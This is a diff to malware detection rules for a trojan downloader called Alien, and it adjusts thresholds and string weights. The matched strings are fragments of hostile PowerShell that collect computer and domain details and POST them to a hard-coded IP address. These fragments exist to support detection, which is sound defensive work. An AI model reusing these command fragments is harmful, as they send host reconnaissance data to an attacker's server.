@@ -10,10 +10,10 @@ rule TrojanDownloader_Win64_Alien_MK_2147982917_0
         severity = "Critical"
         info = "MTB: Microsoft Threat Behavior"
         signature_type = "SIGNATURE_TYPE_PEHSTR_EXT"
-        threshold = "10"
+        threshold = "20"
         strings_accuracy = "High"
     strings:
-        $x_5_1 = "$x=$i+$s+$c.Name+$s+$c.Domain+$s+$c.PartOfDomain+$s+$c.DomainRole" ascii //weight: 5
+        $x_15_1 = "$x=$i+$s+$c.Name+$s+$c.Domain+$s+$c.PartOfDomain+$s+$c.DomainRole" ascii //weight: 15
         $x_3_2 = "irm -Method Post -ContentType \"text/plain\" -Body $x -Uri http://209.99.186.174:8999/role" ascii //weight: 3
         $x_2_3 = "$c=gcim Win32_ComputerSystem" ascii //weight: 2
     condition:
@@ -33,10 +33,10 @@ rule TrojanDownloader_Win64_Alien_MKA_2147982978_0
         severity = "Critical"
         info = "MTB: Microsoft Threat Behavior"
         signature_type = "SIGNATURE_TYPE_PEHSTR_EXT"
-        threshold = "10"
+        threshold = "20"
         strings_accuracy = "High"
     strings:
-        $x_5_1 = "irm -Method Post -Body $x -Uri http://209.99.186.17" ascii //weight: 5
+        $x_15_1 = "irm -Method Post -Body $x -Uri http://209.99.186.17" ascii //weight: 15
         $x_3_2 = "$x=$i+$s+$c.Name+$s+$c.Domain+$s+$c.PartOfDomain+$s+$c.DomainRole;" ascii //weight: 3
         $x_2_3 = "$s=[char]59;$c=gcim Win32_ComputerSystem;" ascii //weight: 2
     condition:
